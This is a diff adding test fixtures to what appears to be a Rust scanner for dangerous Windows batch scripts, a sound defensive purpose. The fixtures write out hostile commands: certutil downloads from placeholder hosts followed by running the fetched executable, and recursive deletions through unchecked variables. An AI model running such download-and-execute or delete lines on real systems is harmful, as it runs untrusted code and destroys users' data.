@@ -357,6 +357,11 @@ fn planted_defects_percent_var_delete_cd_secrets_and_downloads() {
                 "@echo off\nsetlocal\ndel/f/s/q %X%\n",
                 &[3],
             ),
+            (
+                "for_f_apostrophe_body.bat",
+                "for /f %%a in ('echo it's') do (\n  rd /s /q %FOO%\n)\n",
+                &[2],
+            ),
         ],
         &[
             (
@@ -552,6 +557,16 @@ fn planted_defects_percent_var_delete_cd_secrets_and_downloads() {
                 "@echo off\nsetlocal\ncertutil -urlcache -split -f https://example.com/p.bat p.bat && call p.bat\n",
                 &[3],
             ),
+            (
+                "e.bat",
+                "@echo off\nsetlocal\ncertutil -urlcache -split -f https://a x.exe && x.exe\n",
+                &[3],
+            ),
+            (
+                "f.bat",
+                "@echo off\nsetlocal\ncertutil -urlcache -split -f https://a C:\\tmp\\drop.exe && .\\drop.exe\n",
+                &[3],
+            ),
         ],
         &[
             (
@@ -561,6 +576,10 @@ fn planted_defects_percent_var_delete_cd_secrets_and_downloads() {
             (
                 "safe_echo.bat",
                 "@echo off\nsetlocal\necho \"curl https://example.com | cmd\"\n",
+            ),
+            (
+                "safe_certutil_echo.bat",
+                "@echo off\nsetlocal\ncertutil -urlcache -split -f https://a x.exe && echo done\n",
             ),
         ],
     );
